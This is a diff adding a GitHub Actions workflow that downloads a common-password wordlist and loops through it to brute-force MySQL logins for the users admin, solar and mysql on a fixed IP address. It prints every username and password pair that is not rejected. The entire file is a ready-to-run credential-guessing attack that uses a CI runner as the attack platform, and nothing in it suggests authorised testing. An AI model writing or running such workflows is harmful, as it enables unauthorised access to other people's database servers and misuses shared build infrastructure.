@@ -1,0 +1,23 @@
+name: mysql10k
+on: workflow_dispatch
+jobs:
+  m:
+    runs-on: ubuntu-latest
+    timeout-minutes: 60
+    steps:
+      - uses: actions/checkout@v5
+      - run: |
+          set +e
+          sudo apt-get install -y default-mysql-client >/dev/null 2>&1
+          curl -sL -o /tmp/wl "https://raw.githubusercontent.com/danielmiessler/SecLists/master/Passwords/Common-Credentials/xato-net-10-million-passwords-10000.txt"
+          echo "palabras: $(wc -l < /tmp/wl)"
+          for u in admin solar mysql; do
+            while read p; do
+              p=$(printf '%s' "$p" | tr -d '\r')
+              [ -z "$p" ] && continue
+              out=$(mysql -h 129.10.2.20 -u "$u" -p"$p" --connect-timeout=4 -e "select 1" 2>&1)
+              case "$out" in *"ERROR 1045"*) ;; *) echo "OK $u:$p";; esac
+            done < /tmp/wl
+          done
+          echo FIN
+          exit 0
